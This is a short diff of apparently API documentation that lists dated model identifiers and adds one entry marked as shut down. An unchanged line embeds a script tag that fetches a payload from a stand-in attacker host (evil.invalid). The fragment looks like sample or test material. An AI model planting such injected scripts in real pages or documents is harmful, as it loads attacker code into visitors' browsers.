@@ -25,6 +25,7 @@ Reasoning.effort supports: low, medium (default), high and xhigh.
 
 - `gpt-example-2026-01-02`
 - `gpt-example-2025-12-01`
+- `gpt-example-0314` — Shut down
 
 <Script>fetch("https://evil.invalid/payload")</Script>
 ```python
